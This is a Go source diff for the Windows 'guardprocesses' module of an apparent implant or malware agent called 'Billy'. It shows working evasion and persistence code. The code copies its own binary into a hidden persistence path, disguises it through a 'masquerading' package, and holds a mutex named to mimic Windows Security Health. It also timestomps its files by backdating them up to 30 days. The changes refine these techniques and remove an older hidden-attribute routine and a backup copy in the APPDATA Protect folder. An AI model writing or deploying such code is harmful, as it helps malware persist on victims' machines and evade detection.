@@ -1,10 +1,12 @@
 //go:build windows
-// +build windows
 
 package guardprocesses
 
 import (
+	"Billy/agent/internal/MITRE/masquerading"
 	"Billy/domain/constants"
+	"crypto/rand"
+	"encoding/binary"
 	"log/slog"
 	"os"
 	"os/exec"
@@ -61,22 +63,20 @@ func restoreBinaryWindows() {
 	os.MkdirAll(constants.PersistenceDir_Windows, 0700)
 	os.WriteFile(constants.HiddenPath_Windows, selfData, 0755)
 
-	setHiddenAttribute(constants.HiddenPath_Windows)
-
-	backupDir := filepath.Join(os.Getenv("APPDATA"), "Microsoft", "Protect")
-	backupPath := filepath.Join(backupDir, constants.PersistenceName_Windows)
-	os.MkdirAll(backupDir, 0700)
-	os.WriteFile(backupPath, selfData, 0755)
+	_ = masquerading.Camouflage(constants.HiddenPath_Windows)
 }
 
 func (g *windowsGuardProcesses) goroutine2_MutexCheck() {
 	kernel32 := windows.NewLazyDLL("kernel32.dll")
-	procCreateMutex := kernel32.NewProc("CreateMutexW")
+	procCreateMutexW := kernel32.NewProc("CreateMutexW")
 
-	mutexName, _ := windows.UTF16PtrFromString("Global\\WindowsSecurityHealth")
-	handle, _, _ := procCreateMutex.Call(0, 0, uintptr(unsafe.Pointer(mutexName)))
+	mutexName, err := windows.UTF16PtrFromString("Global\\WindowsSecurityHealth")
+	if err != nil {
+		return
+	}
 
-	if handle == 0 {
+	handle, _, lastErr := procCreateMutexW.Call(0, 0, uintptr(unsafe.Pointer(mutexName)))
+	if handle == 0 || lastErr == windows.ERROR_ALREADY_EXISTS {
 		slog.Info("[!] Another instance detected, exiting")
 		os.Exit(0)
 	}
@@ -198,24 +198,12 @@ func cleanTempFiles() {
 }
 
 func randomizeTimestampsWindows() {
-	kernel32 := windows.NewLazyDLL("kernel32.dll")
-	procCreateFile := kernel32.NewProc("CreateFileW")
-	procSetFileTime := kernel32.NewProc("SetFileTime")
-	procCloseHandle := kernel32.NewProc("CloseHandle")
-	procGetSystemTime := kernel32.NewProc("GetSystemTime")
-
-	type systemtime struct {
-		Year, Month, DayOfWeek, Day, Hour, Minute, Second, Milliseconds uint16
+	var seed [8]byte
+	if _, err := rand.Read(seed[:]); err != nil {
+		return
 	}
-
-	var st systemtime
-	procGetSystemTime.Call(uintptr(unsafe.Pointer(&st)))
-
-	randomHour := uint16(time.Now().Unix() % 24)
-	randomMinute := uint16(time.Now().Unix() % 60)
-
-	st.Hour = randomHour
-	st.Minute = randomMinute
+	offset := int64(binary.LittleEndian.Uint64(seed[:]) % uint64(720*time.Hour))
+	ftime := windows.NsecToFiletime(time.Now().Add(-time.Duration(offset)).UnixNano())
 
 	paths := []string{
 		constants.HiddenPath_Windows,
@@ -223,27 +211,15 @@ func randomizeTimestampsWindows() {
 	}
 
 	for _, path := range paths {
-		ptr, _ := windows.UTF16PtrFromString(path)
-		handle, _, _ := procCreateFile.Call(
-			uintptr(unsafe.Pointer(ptr)),
-			uintptr(0x40000000),
-			uintptr(0x1),
-			0,
-			uintptr(0x3),
-			0,
-			0,
-		)
-		if handle != 0 && handle != ^uintptr(0) {
-			procSetFileTime.Call(handle, 0, 0, uintptr(unsafe.Pointer(&st)))
-			procCloseHandle.Call(handle)
+		ptr, err := windows.UTF16PtrFromString(path)
+		if err != nil {
+			continue
 		}
+		handle, err := windows.CreateFile(ptr, windows.GENERIC_WRITE, windows.FILE_SHARE_READ, nil, windows.OPEN_EXISTING, windows.FILE_ATTRIBUTE_NORMAL, 0)
+		if err != nil {
+			continue
+		}
+		windows.SetFileTime(handle, &ftime, &ftime, &ftime)
+		windows.CloseHandle(handle)
 	}
-}
-
-func setHiddenAttribute(path string) {
-	kernel32 := windows.NewLazyDLL("kernel32.dll")
-	procSetFileAttributes := kernel32.NewProc("SetFileAttributesW")
-
-	ptr, _ := windows.UTF16PtrFromString(path)
-	procSetFileAttributes.Call(uintptr(unsafe.Pointer(ptr)), uintptr(0x2))
 }
